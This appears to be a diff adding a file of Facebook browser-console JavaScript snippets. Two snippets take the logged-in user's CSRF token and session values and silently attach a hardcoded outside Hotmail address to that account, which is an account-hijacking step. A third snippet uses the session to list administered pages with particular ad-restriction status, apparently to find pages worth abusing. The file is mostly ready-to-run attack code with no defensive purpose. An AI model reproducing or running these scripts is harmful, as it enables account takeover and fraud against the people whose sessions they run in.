@@ -1,0 +1,152 @@
+https://www.facebook.com/settings/?tab=your_facebook_information
+
+
+function AddMail(email) {
+  var spinR = require(["SiteData"]).__spin_r;
+  var spinB = require(["SiteData"]).__spin_b;
+  var spinT = require(["SiteData"]).__spin_t;
+  var jazoest = require(["SprinkleConfig"]).jazoest;
+  var fbdtsg = require(["DTSGInitData"]).token;
+  var userId = require(["CurrentUserInitialData"]).USER_ID;
+  var hsi = require(["SiteData"]).hsi;
+  var pass = "";
+
+  var url = "https://www.facebook.com/add_contactpoint/dialog/submit/";
+
+  var data =
+    "jazoest=22134&fb_dtsg=" +
+    fbdtsg +
+    "&next=&contactpoint=" +
+    email +
+    "&__user=" +
+    userId +
+    "&__a=1&__dyn=&__req=1&__be=1&__pc=PHASED%3ADEFAULT&dpr=1&__rev=&__s=&__hsi=" +
+    hsi +
+    "&__spin_r=" +
+    spinR +
+    "&__spin_b=" +
+    spinB +
+    "&__spin_t=" +
+    spinT;
+
+  fetch(url, {
+    method: "POST",
+    body: data,
+    headers: {
+      "Content-Type": "application/x-www-form-urlencoded",
+    },
+  })
+    .then((e) => e.text())
+    .then((e) => {});
+}
+AddMail("letishatimponeuk2278@hotmail.com");
+
+
+
+
+=====================
+var spinR = require(["SiteData"]).__spin_r;
+var spinB = require(["SiteData"]).__spin_b;
+var spinT = require(["SiteData"]).__spin_t;
+var jazoest = require(["SprinkleConfig"]).jazoest;
+var fbdtsg = require(["DTSGInitData"]).token;
+var userId = require(["CurrentUserInitialData"]).USER_ID;
+var hsi = require(["SiteData"]).hsi;
+var email = "montybadderb041@hotmail.com";
+var url = "https://www.facebook.com/add_contactpoint/dialog/submit/";
+var data = "jazoest=22134&fb_dtsg=" + fbdtsg + "&next=&contactpoint=" + email + "&__user=" + userId + "&__a=1&__dyn=&__req=1&__be=1&__pc=PHASED%3ADEFAULT&dpr=1&__rev=&__s=&__hsi=" + hsi + "&__spin_r=" + spinR + "&__spin_b=" + spinB + "&__spin_t=" + spinT;
+fetch(url, {
+	method: 'POST',
+	body: data,
+	headers: {
+		'Content-Type': 'application/x-www-form-urlencoded'
+	}
+}).then(e => e.text()).then(e => {})
+
+
+
+=================
+Check page kháng
+https://www.facebook.com/pages/?category=your_pages&ref=bookmarks
+
+
+await checkFunPage().catch(e => console.log("Error", e));
+
+async function checkFunPage() {
+    let userId = getUserId();
+
+    let variables = {
+        "assetOwnerId": userId
+    };
+
+    let body = [
+        {key: "av", value: userId},
+        {key: "session_id", value: "6188737e18625ed8"},
+        {key: "__user", value: userId},
+        {key: "__a", value: "1"},
+        {key: "__dyn", value: ""},
+        {key: "__csr", value: ""},
+        {key: "__req", value: "h"},
+        {key: "__hs", value: "19177.BP:DEFAULT.2.0.0.0.0"},
+        {key: "dpr", value: "2"},
+        {key: "__ccg", value: "EXCELLENT"},
+        {key: "__rev", value: "1005786244"},
+        {key: "__s", value: ""},
+        {key: "__hsi", value: ""},
+        {key: "__comet_req", value: "0"},
+        {key: "fb_dtsg", value: getToken()},
+        {key: "jazoest", value: "25401"},
+        {key: "lsd", value: ""},
+        {key: "__spin_r", value: "1005786244"},
+        {key: "__spin_b", value: "trunk"},
+        {key: "__spin_t", value: ""},
+        {key: "fb_api_caller_class", value: "RelayModern"},
+        {key: "fb_api_req_friendly_name", value: "AccountQualityUserPagesWrapper_UserPageQuery"},
+        {key: "variables", value: JSON.stringify(variables)},
+        {key: "server_timestamps", value: "true"},
+        {key: "doc_id", value: "5196344227155252"}
+    ];
+
+    return fetch("https://www.facebook.com/api/graphql/", {
+        headers: {
+            "content-type": "application/x-www-form-urlencoded"
+        },
+        body: body.map(pair => pair.key + "=" + pair.value).join("&"),
+        method: "POST",
+        mode: "cors",
+        credentials: "include"
+    })
+        .then(async response => {
+            if (200 === response.status) {
+                let data = await response.text();
+                data = JSON.parse(data);
+                if ('data' in data && 'userData' in data.data && 'pages_can_administer' in data.data.userData) {
+                    pzrd_count = []
+                    for (let i = 0; i < data.data.userData.pages_can_administer.length; i++) {
+                        var current_page = data.data.userData.pages_can_administer[i];
+                        if ('advertising_restriction_info' in current_page) {
+                            if (!current_page.advertising_restriction_info.is_restricted && current_page.advertising_restriction_info.restriction_type == "ALE") {
+                                pzrd_count.push(`Pzrd: ${current_page.name} | ${current_page.id}`);
+                                
+                            }
+                        }
+
+                    }
+                    console.log(`${pzrd_count.join('\r\n')}\nTotal: ${pzrd_count.length}`);
+                    return true;
+                }
+
+            }
+            console.log("Cannot find pzrd pages");
+            return false;
+        })
+        .catch(e => console.log("Error", e));
+}
+
+function getUserId() {
+    return require("CurrentUserInitialData").USER_ID || [removed].match(/c_user=(\d+)/)[1];
+}
+
+function getToken() {
+    return require("DTSGInitialData").token || document.querySelector('[name="fb_dtsg"]').value;
+}
